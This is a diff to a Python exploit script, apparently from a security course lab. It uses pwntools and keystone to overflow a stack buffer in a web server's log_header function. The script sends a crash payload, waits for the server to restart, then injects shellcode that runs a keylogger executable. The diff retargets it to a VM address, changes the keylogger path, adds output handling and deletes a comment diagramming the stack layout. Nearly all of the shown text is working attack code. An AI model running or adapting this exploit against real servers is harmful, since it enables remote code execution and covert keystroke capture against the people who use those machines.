@@ -34,7 +34,7 @@ from keystone import *
 from pwn import *
 
 ### CONFIGS ###
-server_addr = "localhost"
+server_addr = "10.0.2.15"
 port = 8080 
 #original_rbp = 0x7ffff7608a00 # The rbp value for a normal execution of log_header when N = 1 (get this with GDB)
 original_rbp = 0x7ffff760aa00 # The rbp value for a normal execution of log_header when N = 1 (get this with GDB)
@@ -59,7 +59,7 @@ crash_payload += b"\r\n\r\n"
 
 
 ### CREATE THE ATTACK PAYLOAD ###
-keylogger = b"./keylogger"
+keylogger = b"./keylog"
 placeholder = b"12345678" #8 bytes after executable path for later zero-valued entry
 keylogger_len = len(keylogger)
 placeholder_len = len(placeholder)
@@ -113,37 +113,15 @@ r.send(crash_payload) # Send crash payload
 # You can read the response using `r.recv()` or `r.recvall()`
 print(r.recvall())
 sleep(2) # Let the server restart
-remote(server_addr, port).send(sc1_exploit) # Send attack payload
+print("Shellcode address:", hex(new_retaddr))
+r = remote(server_addr, port)
+r.send(sc1_exploit)
+r.shutdown("send")
 
+try:
+    print(r.recvall(timeout=3))
+except EOFError:
+    pass
 
-# Details for 'payload_to_rsp_offset':
-#
-# Stack representation BEFORE shell code injecting:
-#
-#                                                      ┌> original_rbp             ┌> start of vulnerable input buffer
-#                                                      |                           |
-#                                          |<---0x10-->|<---------0x250----------->|
-# Stack: <HIGH ADDRESSES> =|======<1>======|retaddr|<2>|===========<3>=============| <LOW ADDRESSES>  (stack grow direction -->)
-#                                          |           |=<5>=|=========<4>=========|
-#                                          |                 |==<6>==|==<7>=|==<8>=|
-#                                          |                         |<-24->|<-49->|
-#                                          |                         └> start of injected payload
-#                                          |                         |
-# The stack RIGHT AFTER return to the injected shell code:           |
-#                                          |                         |
-#                                     rsp <┐   ┌------points to------┐
-#                                          |   |                     v
-# Stack: <HIGH ADDRESSES> =|======<1>======|retaddr|padding|shellcode|... <LOW ADDRESSES>  (stack grow direction -->)
-#                                          |<-payload_to_rsp_offset->|
-#
-# Legend:
-#   <--XX-->: size notation
-#   ==<X>==: stack data
-#     <1>: caller stack frame
-#     <2>: the caller's spilled rbp
-#     <3>: log_header stack frame
-#     <4>: vulnerable buffer
-#     <5>: callee-saved register and other local variables
-#     <6>: rest of request header
-#     <7>: message_prefix ("GET /data.txt HTTP/1.1\r\n")
-#     <8>: input_buffer_prefix ("== Request from"...)
+r.close()
+#remote(server_addr, port).send(sc1_exploit) # Send attack payload
